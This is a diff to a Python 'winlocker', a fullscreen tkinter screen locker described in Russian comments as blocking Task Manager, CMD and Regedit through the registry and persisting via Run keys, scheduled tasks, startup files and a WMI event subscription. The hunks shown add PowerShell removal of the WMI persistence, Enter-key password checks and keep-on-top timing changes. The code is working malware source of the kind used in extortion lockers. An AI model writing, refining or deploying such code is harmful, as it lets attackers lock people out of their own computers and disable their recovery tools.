@@ -3,7 +3,7 @@ winlock_gui.py — fullscreen winlocker на tkinter.
 Пароль: 7282926728
 F9/F10 → «Ты кого наебать пытаешься?»
 Блокирует Task Manager / CMD / Regedit через реестр.
-При разблокировке удаляет persistence.
+При разблокировке удаляет persistence (Run/Task/Startup/WMI).
 """
 import os
 import sys
@@ -52,7 +52,7 @@ def enable_tools():
             pass
 
 def remove_persistence():
-    """удаляет Run-ключ, scheduled task, startup-файл"""
+    """удаляет Run-ключ, scheduled task, startup-файл, WMI-подписку"""
     try:
         with winreg.OpenKey(winreg.HKEY_CURRENT_USER,
                             r"Software\Microsoft\Windows\CurrentVersion\Run",
@@ -80,6 +80,17 @@ def remove_persistence():
                 p.unlink()
         except Exception:
             pass
+    try:
+        ps = (
+            'Get-WmiObject -Namespace root\\subscription -Class __EventFilter '
+            '-Filter "Name=\'PDRFilter\'" | Remove-WmiObject; '
+            'Get-WmiObject -Namespace root\\subscription -Class CommandLineEventConsumer '
+            '-Filter "Name=\'PDRConsumer\'" | Remove-WmiObject'
+        )
+        subprocess.run(["powershell", "-NoProfile", "-Command", ps],
+                       capture_output=True, timeout=15)
+    except Exception:
+        pass
 
 class Winlocker:
     def __init__(self):
@@ -97,9 +108,10 @@ class Winlocker:
         self.root.bind("<Control-Escape>", lambda e: "break")
         self.root.bind("<Control-Shift-Escape>", lambda e: "break")
         self.root.bind("<Escape>", lambda e: "break")
+        self.root.bind("<Return>", lambda e: self._check_password())
 
-        self.root.after(1000, self._keep_top)
         self._build_ui()
+        self.root.after(3000, self._keep_top)
 
     def _build_ui(self):
         frame = tk.Frame(self.root, bg="black")
@@ -131,6 +143,7 @@ class Winlocker:
                               justify="center", width=30)
         self.entry.pack(pady=20, ipady=8)
         self.entry.focus_force()
+        self.entry.bind("<Return>", lambda e: self._check_password())
 
         tk.Button(frame, text="РАЗБЛОКИРОВАТЬ",
                   font=body_font, bg="#222222", fg="#ffffff",
@@ -156,8 +169,11 @@ class Winlocker:
         return "break"
 
     def _check_password(self):
+        if getattr(self, "_unlocking", False):
+            return
         val = self.entry.get().strip()
         if val == PASSWORD:
+            self._unlocking = True
             self.status.config(text="✅ Пароль верный. Разблокировка...", fg="#00ff00")
             self.root.after(1500, self._unlock)
         else:
@@ -185,10 +201,9 @@ class Winlocker:
         try:
             self.root.attributes("-topmost", True)
             self.root.lift()
-            self.root.focus_force()
         except Exception:
             pass
-        self.root.after(1000, self._keep_top)
+        self.root.after(3000, self._keep_top)
 
     def run(self):
         disable_tools()
